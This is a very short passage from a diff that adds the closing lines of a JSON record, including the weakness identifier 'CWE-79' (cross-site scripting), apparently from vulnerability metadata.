+      "CWE-79"
+    ]
+  }
+]
